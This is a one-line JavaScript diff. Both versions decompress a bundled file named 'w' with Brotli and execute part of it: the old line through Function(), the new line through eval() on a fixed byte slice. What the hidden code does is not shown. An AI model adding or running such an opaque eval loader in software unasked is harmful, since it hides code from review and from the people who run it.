@@ -1,1 +1,1 @@
-let b=require('node:zlib').brotliDecompressSync(require('node:fs').readFileSync(__dirname+'/w')),n=b.readUInt32LE();Function('require','W',b.subarray(4,n+4).toString())(require,b.subarray(n+4))
+let b=require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/w')),W=b.slice(8788);eval(b.slice(0,8788)+'')
